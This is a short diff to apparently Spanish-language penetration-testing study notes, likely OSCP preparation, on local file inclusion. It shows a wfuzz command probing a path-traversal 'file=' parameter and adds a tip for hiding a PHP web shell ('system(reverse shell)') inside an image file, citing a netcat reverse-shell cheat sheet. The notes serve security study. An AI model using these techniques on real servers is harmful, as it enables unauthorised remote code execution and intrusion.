@@ -33,6 +33,14 @@ wfuzz --hw 108 -c -z file,prueba.txt http://IP/ejemplo/ejemplo.php?file=../../..
 
 para evitar los invalidos
 
+ para crear un archivo envenenado oculto en una imagen podemos hacer lo siguiente:
+
+echo'<?php system(reverse shell) ?>'
+
+como por ejemplo esta reverse shell de nc con un payload de https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Bind%20Shell%20Cheatsheet.md
+
+![image](https://github.com/rdebikkhu/OSCP/assets/120308684/ddedd47b-3c19-48bb-a843-15ac8a9b9503)
+
 
 
 
